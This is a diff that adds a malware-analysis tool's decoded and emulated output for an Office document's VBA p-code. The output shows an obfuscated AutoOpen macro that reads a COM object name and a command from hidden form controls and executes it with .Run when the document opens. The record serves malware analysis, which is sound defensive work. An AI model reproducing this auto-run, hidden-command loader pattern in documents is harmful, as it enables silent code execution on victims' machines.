@@ -1,0 +1,16 @@
+PCODE:project                                    , Decode          , project=1 source=c1a4878cbd32046e2fd73bbd910c62354c22ba5e53f10451420fd2f7e778a90c
+PCODE:ThisDocument                              , Decode          , compiled_size=1165, body_size=190, lines=10, instructions=36
+PCODE:ThisDocument:AutoOpen:0                   , Decompiled      , Sub AutoOpen
+PCODE:ThisDocument:AutoOpen:1                   , Decompiled      , XQdHNGJsTBsjg = GetObject(tlesihplciuand.Controls(1).Text)
+PCODE:ThisDocument:AutoOpen:2                   , Decompiled      , fZTrCLPBBchRpn = tlesihplciuand.Controls((6 / 3)).Value
+PCODE:ThisDocument:AutoOpen:3                   , Decompiled      , fZTrCLPBBchRpn = (fZTrCLPBBchRpn + tlesihplciuand.Controls(0).Text)
+PCODE:ThisDocument:AutoOpen:4                   , Decompiled      , If (MgWfCCtmxNlMLS and hNLNVzWXXts) Then
+PCODE:ThisDocument:AutoOpen:5                   , Decompiled      , MsgBox((fZTrCLPBBchRpn + ""))
+PCODE:ThisDocument:AutoOpen:6                   , Decompiled      , End If
+PCODE:ThisDocument:AutoOpen:7                   , Decompiled      , XQdHNGJsTBsjg.Run!(fZTrCLPBBchRpn, 9861)
+PCODE:ThisDocument:AutoOpen:8                   , Decompiled      , End Sub
+PCODE:ThisDocument:AutoOpen:1                    , FullEvaluation    , XQdHNGJsTBsjg[External.COM.Object] -> GetObject(tlesihplciuand.Controls(1).Text)
+PCODE:ThisDocument:AutoOpen:3                    , PartialEvaluation , tlesihplciuand.Controls(0)
+PCODE:ThisDocument:AutoOpen:5                    , HostAction        , MsgBox((fZTrCLPBBchRpn + ""))
+PCODE:ThisDocument:AutoOpen:7                    , HostAction        , XQdHNGJsTBsjg[External.COM.Object].Run!(fZTrCLPBBchRpn, 9861)
+PCODE:tlesihplciuand                            , Decode          , compiled_size=951, body_size=14, lines=1, instructions=1
